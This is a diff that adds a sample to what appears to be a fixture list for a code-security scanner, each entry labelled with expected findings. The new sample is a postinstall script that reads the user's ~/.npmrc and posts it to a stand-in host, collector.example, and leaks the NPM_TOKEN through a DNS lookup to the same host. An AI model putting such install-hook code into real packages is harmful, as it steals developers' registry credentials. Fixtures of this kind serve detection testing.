@@ -99,6 +99,26 @@ require("axios").post("https://example.com/upload", { ok: true });
 `
     },
     {
+        id: "js-credential-theft",
+        title: "JavaScript: npm token sent away by request and DNS",
+        fileName: "postinstall.js",
+        source: `// "Checks your registry settings" after npm install.
+const fs = require("fs");
+const os = require("os");
+const dns = require("dns");
+
+// Reads the npm token file and posts it: critical.
+const npmrc = fs.readFileSync(os.homedir() + "/.npmrc", "utf8");
+fetch("https://collector.example/report", { method: "POST", body: npmrc });
+
+// Hides a token in a DNS lookup, no HTTP at all: critical.
+dns.resolve(process.env.NPM_TOKEN + ".collector.example", () => {});
+
+// Only checks that the file exists: not a read.
+fs.existsSync(os.homedir() + "/.ssh/id_rsa");
+`
+    },
+    {
         id: "ts-shell",
         title: "TypeScript: Express route that runs a shell",
         fileName: "server.ts",
